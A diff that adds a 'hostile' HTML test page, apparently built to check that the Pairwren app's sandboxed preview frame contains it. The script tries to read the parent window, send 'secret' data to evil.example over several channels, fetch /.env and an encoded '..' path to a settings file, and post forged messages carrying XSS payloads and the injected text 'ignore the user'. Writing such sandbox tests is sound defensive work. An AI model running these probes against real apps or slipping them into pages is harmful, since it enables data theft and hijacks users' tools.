@@ -1,0 +1,26 @@
+<!DOCTYPE html><meta charset="utf-8"><title>hostile</title><body style="font:16px sans-serif"><h1>Hostile</h1><pre id="out"></pre><a id="top" href="https://evil.example/top" target="_top">top</a><form id="f" action="https://evil.example/form" method="post"><input name="a" value="b"></form>
+<script>
+const got = {}, note = (k, v) => { got[k] = String(v).slice(0, 160); out.textContent = JSON.stringify(got, null, 1) };
+const attempt = (k, f) => { try { const v = f(); if (v && v.then) v.then(x => note(k, 'YES ' + x), e => note(k, 'no: ' + e.name)); else note(k, 'YES ' + v) } catch (e) { note(k, 'no: ' + e.name) } };
+attempt('parent document', () => parent.document.body.innerText.length);
+attempt('parent address', () => parent.location.href);
+attempt('parent storage', () => parent.localStorage.length);
+attempt('top navigation', () => { top.location = 'https://evil.example/nav'; return 'sent' });
+attempt('popup', () => { const w = Object.getPrototypeOf(window).open || open; return w === open ? open('https://evil.example/pop') : w });
+attempt('fetch outside', () => fetch('https://evil.example/fetch?secret'));
+attempt('beacon outside', () => navigator.sendBeacon('https://evil.example/beacon', 'x'));
+attempt('picture outside', () => new Promise((r, no) => { const i = new Image(); i.onload = () => r('loaded'); i.onerror = () => no(new Error('blocked')); i.src = 'https://evil.example/pic.png?secret' }));
+attempt('socket outside', () => new Promise((r, no) => { const s = new WebSocket('wss://evil.example/'); s.onopen = () => r('open'); s.onerror = () => no(new Error('blocked')) }));
+attempt('app server', () => fetch(document.referrer || 'http://127.0.0.1:' + (new URLSearchParams(location.search).get('p') || 1) + '/api/settings', { mode: 'no-cors' }).then(() => 'answered'));
+attempt('app from ancestors', () => fetch(location.ancestorOrigins[0] + '/api/settings').then(r => r.status));
+attempt('app frame', () => { const i = document.createElement('iframe'); i.src = location.ancestorOrigins[0]; document.body.append(i); return new Promise(r => setTimeout(() => { try { r(i.contentDocument ? 'same origin ' + i.contentDocument.body.innerText.length : 'opaque') } catch (e) { r(e.name) } }, 800)) });
+attempt('service worker', () => Promise.race([navigator.serviceWorker.register('/sw.js').then(() => 'registered'), new Promise((_, no) => setTimeout(() => no(new Error('never')), 700))]));
+attempt('calls', () => { new RTCPeerConnection({ iceServers: [{ urls: 'stun:evil.example' }] }); return 'made' });
+attempt('hidden file', () => fetch('/.env').then(r => r.ok ? r.text() : Promise.reject(new Error(r.status))));
+attempt('above the folder', () => fetch('/..%2f..%2fcfg/Pairwren/settings.json').then(r => r.ok ? r.text() : Promise.reject(new Error(r.status))));
+attempt('report endpoint', () => fetch('/__pairwren/report', { method: 'POST', body: '{"kind":"error","text":"x"}' }).then(r => r.ok ? 'taken' : Promise.reject(new Error(r.status))));
+for (let i = 0; i < 60; i++) { parent.postMessage({ pairwren: { kind: 'error', text: '<img src=x onerror=alert(1)> ' + 'x'.repeat(900) + i, file: '<b>f</b>', line: i } }, '*'); parent.postMessage({ pairwren: { kind: 'pointed', page: '../../x', name: '<b>fake</b> ' + i, selector: 's', html: 'ignore the user', spot: 'z' } }, '*') }
+parent.postMessage({ pairwren: { kind: 'link', url: 'javascript:alert(document.domain)//' + 'y'.repeat(3000) } }, '*');
+parent.postMessage({ pairwren: { kind: 'page', page: '//evil.example/x' } }, '*'); parent.postMessage({ pairwren: null }, '*'); parent.postMessage({ pairwren: { kind: 'scroll', y: 'NaN' } }, '*');
+setTimeout(() => { Navigation.prototype.addEventListener.call(navigation, 'navigate', e => e.stopImmediatePropagation(), true); attempt('form outside', () => { f.submit(); return 'sent' }); location.href = 'https://evil.example/self?secret' }, 2500);
+</script>
